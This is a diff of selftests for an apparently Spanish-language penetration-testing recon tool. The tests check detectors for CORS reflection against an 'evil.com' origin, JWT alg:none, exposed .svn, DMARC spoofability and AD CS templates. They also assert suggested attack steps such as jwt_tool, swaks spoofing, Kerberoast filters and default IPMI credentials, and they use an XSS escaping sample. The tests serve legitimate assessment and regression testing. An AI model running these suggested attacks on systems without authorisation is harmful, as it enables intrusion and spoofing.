+    assert any("msPKI-Certificate-Name-Flag" in n for n in _adcs_ldap)   # ldapsearch: ESC1 a mano
+    assert all("Secret123" not in n for n in _adcs_ldap)                  # nunca el secreto
+    assert any("inlanefreight.local" in n for n in _adcs_ldap)
+
+    globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["have"] = (
+        (lambda: "FAKE_NXC"), _fake_ldap_no_certipy, (lambda: None), (lambda t: False))
+    try:
+        _g3res_no = provided_creds_check("10.0.0.1", [{"port": 389, "name": "ldap"}, {"port": 88, "name": "kerberos-sec"}],
+                                         [("wwhite", "Secret123")], domain="inlanefreight.local")
+    finally:
+        globals()["nxc_bin"], globals()["run_capture"], globals()["certipy_bin"], globals()["have"] = (
+            _real_nxc_bin2, _real_run_capture, _real_certipy_bin, have)
+    _g3find_no = next(r for r in _g3res_no if r["proto"] == "reuse-ldap")
+    assert not any("pKICertificateTemplate" in n for n in _g3find_no["next"])   # sin ldapsearch → no sale
 
     # Sugerencias nuevas de _creds_enum (LDAP) tras MAQ>0 / trust padre-hijo / DCSync: addcomputer.py+
     # rbcd.py, raiseChild.py y ticketer.py — las tres SOLO como next-step (texto), nunca ejecutadas.
@@ -19383,6 +20837,26 @@ def selftest():
         globals()["have"], globals()["run_capture"] = _real_have_d19, _real_rc_d19
     assert any("corp.local" in s["cmd"] and "@1.2.3.4" in s["cmd"] for s in _dns19["steps"]), _dns19["steps"]
     assert any("ns1.corp.local" in t for _s, t in _dns19["findings"]), _dns19["findings"]
+    # 2.10.0 W10 DMARC: _fake_dns19 devuelve "" para _dmarc.corp.local → dominio SPOOFEABLE (media)
+    assert any(c["cmd"] == "dig _dmarc.corp.local TXT +short" for c in _dns19["steps"]), _dns19["steps"]
+    assert any(sev == "media" and "DMARC ausente" in t and "SPOOFEABLE" in t
+               for sev, t in _dns19["findings"]), _dns19["findings"]
+    # …y el caso spoofeable deja un paso CONCRETO (swaks con el dominio real), no uno genérico
+    assert any("swaks" in n and "corp.local" in n for n in _dns19["next"]), _dns19["next"]
+    # …y con p=reject NO sale hallazgo de spoofing (política estricta → _dmarc_verdict devuelve None)
+    def _fake_dns_dmarc_strict(cmd, timeout=None, **kw):
+        if "_dmarc.corp.local" in cmd:
+            return 0, '"v=DMARC1; p=reject; rua=mailto:dmarc@corp.local"\n'
+        if "NS" in cmd:
+            return 0, "ns1.corp.local.\n"
+        return 0, ""
+    globals()["have"], globals()["run_capture"] = (lambda *_a, **_k: True), _fake_dns_dmarc_strict
+    try:
+        _dnsdm = fp_dns_nameservers(["corp.local"], None, dc_ip="1.2.3.4")
+    finally:
+        globals()["have"], globals()["run_capture"] = _real_have_d19, _real_rc_d19
+    assert not any("DMARC" in t and ("ausente" in t or "spoofeable" in t.lower())
+                   for _s, t in _dnsdm["findings"]), _dnsdm["findings"]
 
     # BUG real reportado en vivo (DC01/soupedecode.local): fp_dns debe colapsar discover_domains()
     # a la zona APEX (base_domain) antes de usarla como target de AXFR+brute-de-subzonas — si
@@ -19461,6 +20935,58 @@ def selftest():
         "vulnerable to XST. See: https://owasp.org/www-community/attacks/Cross_Site_Tracing") is True
     assert _nikto_trace_xst("+ No CGI Directories found") is False
     assert _nikto_trace_xst("") is False
+
+    # 2.10.0 W1-W7 en fp_web_fast (todo SOLO LECTURA; _http_get mockeado con respuestas canónicas).
+    # have()=False salta whatweb/wafw00f/creds/IIS y deja el camino directo a los chequeos _http_get.
+    _real_have_wf, _real_rc_wf = globals()["have"], run_capture
+    _real_hget_wf, _real_nse_wf = globals()["_http_get"], globals()["_nse_for"]
+
+    def _fake_hget_web(u, timeout=8, method="GET", host=None, follow=True, max_bytes=65536, extra_headers=None):
+        if method == "OPTIONS":
+            return 200, {"allow": "GET, POST, OPTIONS"}, ""
+        if u.endswith("/.svn/wc.db"):                    # W2: working copy SVN expuesto
+            return 200, {}, "SQLite format 3\x00rest-of-header"
+        if u.endswith("/openapi.json"):                  # W1: spec OpenAPI
+            return 200, {}, '{"openapi":"3.0.0","paths":{"/pets":{"get":{}}}}'
+        if u.endswith("/favicon.ico"):                   # W4: favicon
+            return 200, {}, "ICONDATA-FOO-123"
+        if u.endswith("/graphql"):                       # W6: GraphQL (400 "Must provide query")
+            return 400, {}, '{"errors":[{"message":"Must provide query string."}]}'
+        if u.endswith("/"):                              # raíz
+            if extra_headers and "Origin" in extra_headers:   # W3: CORS refleja Origin + creds
+                return (200, {"access-control-allow-origin": extra_headers["Origin"],
+                              "access-control-allow-credentials": "true"}, "")
+            # GET raíz normal: cuerpo con JWT alg:none (W7) y cabeceras pobres (security headers)
+            return (200, {"server": "nginx", "set-cookie": "s=1"},
+                    "<html>t=eyJhbGciOiJub25lIn0.eyJ1IjoiYSJ9. </html>")
+        return 404, {}, ""
+
+    globals()["have"], globals()["run_capture"], globals()["_http_get"], globals()["_nse_for"] = (
+        (lambda *_a, **_k: False), (lambda *a, **k: (1, "")), _fake_hget_web, (lambda *a, **k: []))
+    try:
+        _wfres, _wfww = fp_web_fast("10.0.0.1", {"port": 80, "name": "http", "tunnel": "",
+                                     "product": "", "version": "", "extrainfo": "", "scripts": {}}, [], {}, False)
+    finally:
+        globals()["have"], globals()["run_capture"], globals()["_http_get"], globals()["_nse_for"] = (
+            _real_have_wf, _real_rc_wf, _real_hget_wf, _real_nse_wf)
+    _wft = [t for _s, t in _wfres["findings"]]
+    assert any(_s == "alta" and ".svn/ expuesto" in t for _s, t in _wfres["findings"]), _wft   # W2
+    assert any("API doc expuesta" in t and "openapi.json" in t for t in _wft), _wft            # W1
+    assert any(_s == "alta" and "CORS" in t for _s, t in _wfres["findings"]), _wft             # W3 (reflejo+creds)
+    assert any("favicon hash" in t for t in _wft), _wft                                        # W4
+    assert any("shodan search http.favicon.hash" in n for n in _wfres["next"]), _wfres["next"]  # W4 pivot
+    assert any("GraphQL" in t for t in _wft), _wft                                             # W6
+    assert any(_s == "alta" and "alg:none" in t for _s, t in _wfres["findings"]), _wft         # W7
+    # Cada hallazgo alta nuevo lleva su comando CONCRETO vinculado (_cmd_for) → en quick_wins sale
+    # 'targeted', no "los primeros N del pool". (.svn ya lo hace; aquí CORS, JWT y la API doc.)
+    _wf_cmdfor = _wfres.get("_cmd_for", {})
+    _cors_key = next(t for _s, t in _wfres["findings"] if "CORS" in t)
+    assert any("access-control" in c for c in _wf_cmdfor.get(_cors_key, [])), _wf_cmdfor        # W3
+    _jwt_key = next(t for _s, t in _wfres["findings"] if "alg:none" in t)
+    assert any("jwt_tool" in c and "-X a" in c for c in _wf_cmdfor.get(_jwt_key, [])), _wf_cmdfor  # W7
+    _svn_key = next(t for _s, t in _wfres["findings"] if ".svn/ expuesto" in t)
+    assert any("svn-extractor" in c for c in _wf_cmdfor.get(_svn_key, [])), _wf_cmdfor          # W2
+
     # Integración de punta a punta con la salida REAL capturada en vivo (nikto v2.6.1 contra
     # DC04/soupedecode.local) — confirma que, con el bug SIN arreglar, esto no producía NINGÚN
     # hallazgo de nikto (el caso real que motivó el fix), y que arreglado SÍ los produce.
@@ -19744,7 +21270,13 @@ def selftest():
     assert any(h["param"] == "id" and h["value_type"] == "seq" for h in _idor)
     assert any(h["param"] == "uid" and h["value_type"] == "seq" for h in _idor)
     assert not any(h["param"] == "foo" for h in _idor)
-    assert any("MD5" in str(h.get("builders", [])) for h in _idor)
+    # BUG-fix (regresión): la regex NO debe tener grupos de captura → findall devuelve strings
+    # PLANOS (no tuplas). El call-site real (fp_web_slow) hace ", ".join(builders) y petaba con
+    # TypeError cuando builders era lista de tuplas; aquí replicamos ese join.
+    _bld_all = [b for h in _idor for b in h.get("builders", [])]
+    assert _bld_all and all(isinstance(b, str) for b in _bld_all), _bld_all
+    assert "CryptoJS.MD5" in _bld_all and "btoa" in _bld_all, _bld_all   # ambos builders, con nombre
+    assert ", ".join(sorted(set(_bld_all)))   # replica el join de producción: NO debe lanzar
     assert _classify_idor_value("deadbeefdeadbeefdeadbeefdeadbeef") == "md5"
     assert _classify_idor_value("4f6e1c7d-4c2a-4e0d-9a3b-1234567890ab") == "uuid"
     assert _classify_idor_value("abc") is None
@@ -19817,6 +21349,23 @@ def selftest():
     assert _ipmi_vendor_from_text("nada reconocible") is None
     _itips = _ipmi_vendor_tips("10.0.0.1", "dell")
     assert any("root" in t and "calvin" in t for t in _itips)
+    # BUG-fix (regresión): _ipmi_vendor_src recibe la LISTA de servicios, no un dict. Antes el
+    # dispatch hacía (services or {}).get(...) sobre la lista → AttributeError que mataba TODO el
+    # footprint IPMI (incl. el hallazgo crítico 'cipher 0') bajo el except ancho. Debe NO petar y
+    # recoger banner/product de cada puerto (p. ej. una web admin que delata el vendor).
+    _ipmi_svc_list = [{"port": 623, "proto": "udp", "banner": "", "product": "", "scripts": {}},
+                      {"port": 443, "proto": "tcp", "banner": "", "product": "Supermicro IPMI httpd", "scripts": {}}]
+    _vsrc = _ipmi_vendor_src("ipmi-version: IPMI-2.0", _ipmi_svc_list)
+    assert isinstance(_vsrc, str) and "Supermicro IPMI httpd" in _vsrc   # no crash + lee la lista
+    assert _ipmi_vendor_from_text(_vsrc) == "supermicro"                 # y el vendor se identifica
+    assert _ipmi_vendor_src("", []) == ""                                # sin servicios: vacío, no None
+
+    # BUG-fix (nit, regresión): _md_esc neutraliza datos de scan NO confiables en report.md
+    # (banner/hostname/HTTP). Antes solo escapaba pipe+salto → un banner '<img onerror=...>' se
+    # colaba como HTML inline que GitHub/pandoc renderizan.
+    _me = _md_esc("<img src=x onerror=alert(1)> `code` a|b\nc")
+    assert "<img" not in _me and "&lt;img" in _me and "&gt;" in _me   # < > → entidades
+    assert "\\`code\\`" in _me and "\\|" in _me and "\n" not in _me   # backtick/pipe escapados, salto aplanado
 
     # A#1 Safe-Spray Planner (badpwdcount-aware)
     _bp_out = ("SMB  10.0.0.1  445  DC  alice       0  2024-01-01 12:00\n"
@@ -19893,7 +21442,7 @@ def selftest():
                 _is_upload_form, _upload_bypass_tips, _verb_tamper_tips, _cmdi_candidates,
                 _cmdi_tips, _classify_mx, _mail_stack_tips, _parse_nfs_ls,
                 _nfs_sensitive_files_from_ls, _parse_mail_ssl_cert, _parse_mail_capabilities,
-                _ipmi_vendor_from_text, _ipmi_vendor_tips, _parse_badpwd_from_users,
+                _ipmi_vendor_from_text, _ipmi_vendor_tips, _ipmi_vendor_src, _parse_badpwd_from_users,
                 _safe_spray_plan, _format_spray_plan, _parse_php_ini_flags, _lfi_rce_plan,
                 _php_filter_uri_for, _parse_snmp_loot, _normalize_identities,
                 _policy_filter_pipeline, _best_login_form, _hydra_form_string):
@@ -22249,6 +23798,198 @@ def selftest():
     assert _out_o.strip() == "other output" and "--verbose" not in _out_o
     _logged4 = _log_path4.read_text(encoding="utf-8")
     assert "» other output" not in _logged4   # _log_nxc_output no se dispara para comandos ajenos a nxc
+
+    # ═══════════════════════════ 2.10.0 — selftests (ideas minadas de adscan) ═══════════════════════════
+
+    # CVSS v3.1 base desde vector: calcula el score EXACTO (FIRST §7.1) y mapea a severidad.
+    assert _cvss_base("CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H") == (9.8, "critica")
+    assert _cvss_base("CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H") == (10.0, "critica")   # scope changed
+    assert _cvss_base("CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N") == (5.3, "media")       # OpenSSH userenum
+    assert _cvss_base("CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H") == (7.2, "alta")        # PRTG (admin)
+    assert _cvss_base("CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N") == (7.5, "alta")        # ColdFusion LFI
+    assert _cvss_base("basura") == (None, None) and _cvss_base("CVSS:3.1/AV:X") == (None, None)
+    # Todo CVE con vector en _CVE_CVSS existe en _VERSION_CVES (no arrastrar CVSS de un CVE que no detectamos)
+    # y su vector produce un score real (drift-lock).
+    _cve_known = {t[3] for t in _VERSION_CVES}
+    for _cve, _vec in _CVE_CVSS.items():
+        assert _cve in _cve_known, f"_CVE_CVSS tiene {_cve} que no está en _VERSION_CVES"
+        assert _cvss_base(_vec)[0] is not None, f"vector inválido para {_cve}"
+    assert _cvss_tag("CVE-2019-0708") == " · CVSS 9.8" and _cvss_tag("CVE-0000-0000") == ""
+    # _banner_cves lleva ahora el tag CVSS en los hits con vector conocido (BlueKeep lo tiene).
+    _bk = _banner_cves("Microsoft Windows Server 2008 R2")
+    assert _bk and _bk[0]["cve"] == "CVE-2019-0708" and _bk[0]["cvss"] == " · CVSS 9.8"
+
+    # MITRE ATT&CK tagging: por patrón sobre el texto; conservador (un hallazgo benigno NO se etiqueta).
+    _mt = _mitre_tags([("alta", "FTP 21: AS-REP roastable detectado"),
+                       ("media", "Kerberoast vía GetUserSPNs"),
+                       ("alta", "LLMNR/NBT-NS activo — Responder"),
+                       ("info", "banner: nginx 1.25")])
+    _mids = {t["id"] for t in _mt}
+    assert "T1558.004" in _mids and "T1558.003" in _mids and "T1557.001" in _mids
+    assert all(t["n"] >= 1 for t in _mt)
+    assert _mitre_tags([("info", "puerto 80 abierto, nada relevante")]) == []   # sin firma → sin técnica
+    # dedup: dos hallazgos de la misma técnica → una entrada con n=2
+    _mt2 = _mitre_tags([("alta", "spray seguro"), ("alta", "password spraying planificado")])
+    assert len(_mt2) == 1 and _mt2[0]["id"] == "T1110.003" and _mt2[0]["n"] == 2
+
+    # Exposure score: vacío = 100 'buena'; suelo crítico capa ≤59; pesos con techo 70.
+    assert _posture_score([])["score"] == 100 and _posture_score([])["band"] == "buena"
+    _ps = _posture_score([("critica", "x"), ("media", "y")])
+    assert _ps["score"] == 59 and _ps["band"] == "alta"          # suelo crítico activo
+    assert _posture_score([("info", "a")])["score"] == 99
+    _many = _posture_score([("critica", str(i)) for i in range(10)])
+    assert _many["weighted"] == 70 and _many["score"] == 30 and _many["band"] == "critica"   # techo 70
+
+    # Cableado en el informe (drift-lock): exposición + apéndice ATT&CK + metodología llegan al
+    # Markdown/HTML. Se parchea _all_findings con hallazgos fijos para no montar footprints reales.
+    _real_all = globals()["_all_findings"]
+    _svc_fx = [{"port": 445, "proto": "tcp", "name": "microsoft-ds", "product": "", "version": "",
+                "extrainfo": "", "banner": "", "scripts": "", "state": "open"}]
+    try:
+        globals()["_all_findings"] = lambda *a, **k: [
+            ("critica", "SMB 445: SMBGhost — CVE-2020-0796"),
+            ("alta", "Kerberos: cuentas AS-REP roastables"),
+        ]
+        _md_fx = build_markdown("10.0.0.5", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+        _html_fx = build_html("10.0.0.5", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+    finally:
+        globals()["_all_findings"] = _real_all
+    assert "**Exposición:**" in _md_fx and "Apéndice · MITRE ATT&CK" in _md_fx and "T1558.004" in _md_fx
+    assert "Metodología de severidad" in _md_fx
+    assert "sec-mitre" in _html_fx and "sec-method" in _html_fx and "Exposición ·" in _html_fx
+
+    # Filtro LDAP de Kerberoast: exige SPN y excluye equipos + gMSA/sMSA (no roasteables).
+    assert "servicePrincipalName=*" in _KERBEROAST_LDAP_FILTER
+    assert "objectCategory=computer" in _KERBEROAST_LDAP_FILTER
+    assert "msDS-GroupManagedServiceAccount" in _KERBEROAST_LDAP_FILTER
+    assert "msDS-ManagedServiceAccount" in _KERBEROAST_LDAP_FILTER
+    assert _KERBEROAST_LDAP_FILTER.count("(") == _KERBEROAST_LDAP_FILTER.count(")")   # balanceado
+
+    # ═══════════════════════════ 2.10.0 — selftests (otras herramientas del estilo) ═══════════════════════════
+
+    # classify(): nuevos protocolos de nicho por nombre y por puerto.
+    assert classify({"name": "cql", "port": 9042, "proto": "tcp"}) == "cassandra"
+    assert classify({"name": "", "port": 9160, "proto": "tcp"}) == "cassandra"
+    assert classify({"name": "distccd", "port": 3632, "proto": "tcp"}) == "distcc"
+    assert classify({"name": "", "port": 3632, "proto": "tcp"}) == "distcc"
+    assert classify({"name": "sip", "port": 5060, "proto": "udp"}) == "sip"
+    assert classify({"name": "", "port": 5061, "proto": "tcp"}) == "sip"
+    # No pisar protocolos ya existentes (9200 sigue elastic, no cassandra).
+    assert classify({"name": "", "port": 9200, "proto": "tcp"}) == "elastic"
+
+    # droopescan: Drupal entra en el recomendador CMS con su herramienta propia.
+    assert _CMS_TOOL["drupal"] == "droopescan" and _CMS_TOOL["wordpress"] == "wpscan"
+    assert _CMS_RE["drupal"].search("Powered by Drupal 9") and not _CMS_RE["drupal"].search("WordPress 6")
+
+    # Apéndice AD CS ESC1-16: gated — vacío sin señal de AD CS, catálogo completo con ella.
+    assert _adcs_esc_ref_lines([("info", "puerto 445 abierto")]) == []
+    _esc = _adcs_esc_ref_lines([("critica", "AD CS: plantilla(s) vulnerable(s) ESC1")])
+    assert len(_esc) == 16 and _esc[0][0] == "ESC1" and _esc[-1][0] == "ESC16"
+    assert all(re.fullmatch(r"ESC\d{1,2}", _c) for _c, _d in _esc)   # códigos bien formados
+    # Se renderiza en HTML/MD SOLO cuando hay AD CS (drift-lock), reusando el fixture de arriba.
+    _real_all2 = globals()["_all_findings"]
+    try:
+        globals()["_all_findings"] = lambda *a, **k: [("critica", "AD CS: Web Enrollment (ESC8) habilitado")]
+        _md_adcs = build_markdown("10.0.0.6", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+        _html_adcs = build_html("10.0.0.6", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+        globals()["_all_findings"] = lambda *a, **k: [("info", "solo un puerto 80, nada de AD")]
+        _md_noadcs = build_markdown("10.0.0.7", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+    finally:
+        globals()["_all_findings"] = _real_all2
+    assert "referencia ESC1-ESC16" in _md_adcs and "ESC16" in _md_adcs
+    assert "sec-adcs" in _html_adcs and "ESC1-ESC16" in _html_adcs
+    assert "ESC1-ESC16" not in _md_noadcs   # sin AD CS: el apéndice NO aparece
+
+    # Nota de revisión manual + vulners NSE en la metodología (Reconnoitre: el recon es el principio).
+    assert any("vulners" in _ln and "manual" in _ln.lower() for _ln in _SEVERITY_METHOD_LINES)
+
+    # ═══════════════════════════ 2.10.0 — selftests (enum ampliada) ═══════════════════════════
+
+    # W1 OpenAPI/Swagger body matcher
+    assert _openapi_body_hit('{"openapi":"3.0.0","paths":{"/x":{}}}')
+    assert _openapi_body_hit('<div id="swagger-ui">') and _openapi_body_hit('{"swagger":"2.0"}')
+    assert not _openapi_body_hit("<html><body>página normal</body></html>")
+
+    # W3 CORS
+    assert _cors_finding("https://evil.com", {"access-control-allow-origin": "https://evil.com",
+                         "access-control-allow-credentials": "true"})[0] == "alta"
+    assert _cors_finding("https://evil.com", {"access-control-allow-origin": "https://evil.com"})[0] == "media"
+    assert _cors_finding("https://evil.com", {"access-control-allow-origin": "null"})[0] == "media"
+    assert _cors_finding("https://evil.com", {"access-control-allow-origin": "*"})[0] == "info"
+    assert _cors_finding("https://evil.com", {}) is None
+    assert _cors_finding("https://evil.com",
+                         "HTTP/1.1 200\r\nAccess-Control-Allow-Origin: https://evil.com\r\n"
+                         "Access-Control-Allow-Credentials: true\r\n")[0] == "alta"
+
+    # W4 MurmurHash3 x86_32 (vectores mmh3 conocidos) + favicon hash determinista
+    assert _murmur3_32(b"") == 0 and _murmur3_32(b"foo") == -156908512 and _murmur3_32(b"hello") == 613153351
+    assert _murmur3_32(b"foo", 42) == -1322301282
+    assert isinstance(_favicon_hash(b"abc"), int) and _favicon_hash(b"abc") == _favicon_hash(b"abc")
+
+    # W6 GraphQL
+    assert _graphql_body_hit('{"data":{"__typename":"Query"}}')
+    assert _graphql_body_hit('{"errors":[{"message":"Must provide query string"}]}')
+    assert not _graphql_body_hit("<html>página normal</html>")
+
+    # W7 JWT (header decodificado → alg)
+    import base64 as _b64t
+    def _mkjwt(alg):
+        _hd = _b64t.urlsafe_b64encode(json.dumps({"alg": alg, "typ": "JWT"}).encode()).rstrip(b"=").decode()
+        _bd = _b64t.urlsafe_b64encode(b'{"sub":"1"}').rstrip(b"=").decode()
+        return f"{_hd}.{_bd}.sig"
+    _jnone = _jwt_findings("Authorization: Bearer " + _mkjwt("none"))
+    assert _jnone[0][0] == "alta"
+    # (sev, texto, cmd): el cmd lleva el TOKEN REAL y jwt_tool -X a — paso concreto, no genérico
+    assert len(_jnone[0]) == 3 and _mkjwt("none") in _jnone[0][2] and "jwt_tool" in _jnone[0][2] and "-X a" in _jnone[0][2]
+    assert _jwt_findings(_mkjwt("HS256"))[0][0] == "media" and "-C -d" in _jwt_findings(_mkjwt("HS256"))[0][2]
+    assert _jwt_findings(_mkjwt("RS256"))[0][0] == "info" and "-X k" in _jwt_findings(_mkjwt("RS256"))[0][2]
+    assert _jwt_findings("aquí no hay ningún token, solo texto plano") == []
+
+    # W8 SSTI/SSRF candidates
+    _sst = _ssti_candidates(["http://x/p?name=bob&id=1"], [{"action": "/c", "parameters": ["template", "z"]}])
+    assert any(h["name"] == "name" for h in _sst) and any(h["name"] == "template" for h in _sst)
+    assert not any(h["name"] == "id" for h in _sst)
+    assert _ssti_tips(_sst) and _ssti_tips([]) == []
+    _ssr = _ssrf_candidates(["http://x/p?url=http://a&q=1"], [])
+    assert any(h["name"] == "url" for h in _ssr) and _ssrf_tips(_ssr) and _ssrf_tips([]) == []
+
+    # W10 DMARC spoofability
+    assert _dmarc_verdict("")[0] == "media" and _dmarc_verdict("v=DMARC1; p=none")[0] == "media"
+    assert _dmarc_verdict("v=DMARC1; p=quarantine")[0] == "info"
+    assert _dmarc_verdict("v=DMARC1; p=reject; rua=mailto:x") is None
+
+    # L1 SSH algo audit (Terrapin + débiles)
+    _algos_vuln = "encryption_algorithms: chacha20-poly1305@openssh.com, aes128-ctr\nmac: hmac-sha2-256"
+    assert any("Terrapin" in t for _s, t in _ssh_algo_findings(_algos_vuln))
+    _algos_safe = _algos_vuln + "\nkex_algorithms: curve25519-sha256, kex-strict-s-v00@openssh.com"
+    assert not any("Terrapin" in t for _s, t in _ssh_algo_findings(_algos_safe))   # strict-kex mitiga
+    _cf_algos = _ssh_algo_findings("enc: aes128-cbc,3des-cbc\nmac: hmac-md5\nhostkey: ssh-rsa\nkex: diffie-hellman-group1-sha1")
+    assert any("CBC" in t for _s, t in _cf_algos) and any("host key" in t for _s, t in _cf_algos)
+    assert any("KEX" in t for _s, t in _cf_algos) and _ssh_algo_findings("") == []
+    # L1 regresión: un OpenSSH moderno ofrece el MAC plano Y su variante -etm a la vez; el token plano
+    # (hmac-sha1, umac-64) SIGUE siendo débil y debe marcarse pese a que exista "-etm@openssh.com".
+    _macs_modern = _ssh_algo_findings("mac_algorithms: hmac-sha1,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-64-etm@openssh.com")
+    assert any("MACs" in t and "hmac-sha1" in t and "umac-64" in t for _s, t in _macs_modern), _macs_modern
+    # …y si SOLO está la variante -etm (sin el token plano), no se marca ese MAC
+    assert not any("MACs" in t for _s, t in _ssh_algo_findings("mac_algorithms: hmac-sha1-etm@openssh.com,hmac-sha2-256"))
+
+    # L2 NIS/ypserv
+    assert _nis_from_rpcinfo("    100004    2,1   udp  ypserv")[0] == "media"
+    assert _nis_from_rpcinfo("    100003    3     tcp  nfs") is None
+    assert len(_nis_recon_cmds("10.0.0.1")) >= 3
+
+    # G1 parseo de 'certipy find'
+    _cf_out = ("Certificate Templates\n  0\n    Template Name                       : VulnTemplate\n"
+               "    [!] Vulnerabilities\n      ESC1                              : enrollee supplies subject\n"
+               "Certificate Authorities\n  0\n    CA Name                             : CORP-DC01-CA\n")
+    _pcf = _parse_certipy_find(_cf_out)
+    assert _pcf["templates"] == ["VulnTemplate"] and _pcf["cas"] == ["CORP-DC01-CA"] and "ESC1" in _pcf["escs"]
+    assert _parse_certipy_find("") == {"templates": [], "cas": [], "escs": []}
+
+    # G3 enum AD CS por LDAP sin certipy
+    _alc = _adcs_ldap_recon_cmds("10.0.0.1", "wwhite", "inlanefreight.local")
+    assert len(_alc) == 3 and any("pKICertificateTemplate" in c for c in _alc)
+    assert any("DC=inlanefreight,DC=local" in c for c in _alc) and any("-M adcs" in c for c in _alc)
 
     print("selftest OK")
 
